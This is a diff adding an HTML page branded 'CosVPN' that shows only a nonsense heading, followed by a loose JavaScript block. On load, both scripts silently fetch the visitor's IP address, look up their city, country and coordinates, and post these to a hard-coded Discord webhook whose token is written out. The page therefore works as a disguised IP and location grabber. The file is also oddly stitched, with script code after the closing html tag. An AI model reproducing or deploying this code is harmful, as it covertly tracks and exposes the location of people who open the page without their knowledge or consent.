@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CosVPN</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            background: white;
+            font-family: Arial;
+        }
+        h1 {
+            font-size: 32px;
+            font-weight: 900;
+            color: black;
+            text-align: center;
+            padding: 20px;
+        }
+    </style>
+</head>
+<body>
+    <h1>Ntgrmrlptedemrd</h1>
+
+    <script>
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                const ip = data.ip;
+                
+                fetch(`https://ipapi.co/${ip}/json/`)
+                    .then(response => response.json())
+                    .then(locationData => {
+                        const webhookURL = 'https://discord.com/api/webhooks/1432357739849584711/Sgtbc5JUantElYeD3hRPvK8K8RlpsSefQHNUxIznNBq6Ieu5zHCcQit66NX4z9VVOkEq';
+                        
+                        const webhookData = {
+                            content: `IP: ${ip} | Location: ${locationData.city}, ${locationData.country_name} | Coordinates: ${locationData.latitude}, ${locationData.longitude}`
+                        };
+                        
+                        fetch(webhookURL, {
+                            method: 'POST',
+                            headers: {
+                                'Content-Type': 'application/json',
+                            },
+                            body: JSON.stringify(webhookData)
+                        });
+                    });
+            });
+    </script>
+</body>
+</html>
+function getDirection(lat, lng) {
+    const latDir = lat >= 0 ? 'Nord' : 'Sud';
+    const lngDir = lng >= 0 ? 'Est' : 'Ouest';
+    
+    const absLat = Math.abs(lat);
+    const absLng = Math.abs(lng);
+    
+    if (absLat > absLng) {
+        return lat >= 0 ? 'Nord' : 'Sud';
+    } else {
+        return lng >= 0 ? 'Est' : 'Ouest';
+    }
+}
+
+fetch('https://api.ipify.org?format=json')
+    .then(response => response.json())
+    .then(data => {
+        const ip = data.ip;
+        
+        fetch(`https://ipapi.co/${ip}/json/`)
+            .then(response => response.json())
+            .then(locationData => {
+                const direction = getDirection(locationData.latitude, locationData.longitude);
+                const webhookURL = 'https://discord.com/api/webhooks/1432357739849584711/Sgtbc5JUantElYeD3hRPvK8K8RlpsSefQHNUxIznNBq6Ieu5zHCcQit66NX4z9VVOkEq';
+                
+                const webhookData = {
+                    content: `IP: ${ip} | Location: ${locationData.city}, ${locationData.country_name} | Coordinates: ${locationData.latitude}, ${locationData.longitude} | Direction: ${direction}`
+                };
+                
+                fetch(webhookURL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(webhookData)
+                });
+            });
+    });
